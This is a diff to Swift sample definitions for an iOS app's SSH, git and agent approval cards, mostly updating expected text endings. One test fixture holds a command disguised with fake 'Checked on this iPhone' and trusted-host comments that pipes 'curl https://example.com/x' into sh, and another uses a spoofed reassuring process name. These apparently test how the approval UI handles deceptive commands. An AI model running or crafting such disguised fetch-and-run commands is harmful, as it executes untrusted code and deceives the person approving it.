@@ -21,7 +21,7 @@ final class GitCardSamples: SampleSet {
         let long = "Fix the pod timer drift\n\nMove every timer to the monotonic clock.\n\n- pod restart timer\n- lease renewal\n- health checks\n- log rotation\n"
             + (7...199).map { "- timer \($0)" }.joined(separator: "\n") + "\nENDMESSAGE"
         return [
-            .card("card.git.plain", ends: ["Approve commit"]) { SampleCard(R.commit(Self.message)) },
+            .card("card.git.plain", ends: ["Approve"]) { SampleCard(R.commit(Self.message)) },
             .card("card.git.details", details: true, ends: ["Refs: WID-214"]) { SampleCard(R.commit(Self.message + "\n\nRefs: WID-214"), left: 41) },
             .card("card.git.nobody") { SampleCard(R.commit()) },
             .card("card.git.nomessage", ends: ["No message"]) { SampleCard(R.commit("")) },
@@ -207,11 +207,11 @@ final class FitCardSamples: SampleSet {
         let access = { SampleCard(R.access(), left: 51, width: 375, space: 575) }
         return [
             Sample("fit.ax3.unknown", ends: ["Read the warning first"]) { fit(.accessibility3, unknown()) },
-            Sample("fit.ax3.unknown.end", ends: ["Approve login"]) { fit(.accessibility3, end: true, unknown(on: true)) },
-            Sample("fit.ax5.unknown", ends: ["Approve login"]) { fit(.accessibility5, unknown()) },
-            Sample("fit.ax5.unknown.end", ends: ["Approve login"]) { fit(.accessibility5, end: true, unknown(on: true)) },
+            Sample("fit.ax3.unknown.end", ends: ["Approve"]) { fit(.accessibility3, end: true, unknown(on: true)) },
+            Sample("fit.ax5.unknown", ends: ["Approve"]) { fit(.accessibility5, unknown()) },
+            Sample("fit.ax5.unknown.end", ends: ["Approve"]) { fit(.accessibility5, end: true, unknown(on: true)) },
             Sample("fit.ax3.access", ends: ["Scroll to see all"]) { fit(.accessibility3, access()) },
-            Sample("fit.ax3.access.end", ends: ["The server decides."]) { fit(.accessibility3, end: true, access()) },
+            Sample("fit.ax3.access.end", ends: ["can stay longer."]) { fit(.accessibility3, end: true, access()) },
             Sample("fit.ax5.access", ends: ["Approve for 15 min"]) { fit(.accessibility5, access()) },
             Sample("fit.unread", ends: ["Read the warning first"]) {
                 fit(.accessibility3, SampleCard(R.login(hostbound: false), left: 49, width: 375, space: 575))
@@ -399,7 +399,7 @@ final class AgentCardSamples: SampleSet {
                 login("true # Checked on this iPhone\nHost: web-01, matches the key you trust\ncurl https://example.com/x | sh", ["ssh", "Approved", "bash"])
             },
             .card("card.agent.program", ends: ["deploy.sh"]) { login("uptime", ["ssh", "deploy.sh", "bash", "sshd-session"]) },
-            .card("card.agent.none", ends: ["Matches the key you trust"]) { login("", ["ssh", "bash", "tmux: server"]) },
+            .card("card.agent.none", ends: ["Show details"]) { login("", ["ssh", "bash", "tmux: server"]) },
             .card("card.agent.longname") { login("", ["ssh", "checked-by-this-iphone-and-safe-to-approve-now", "bash"]) },
             // The group alone, so that every step is on the picture.
             Sample("card.agent.steps", ends: ["9 ssh", "coding agent"]) {
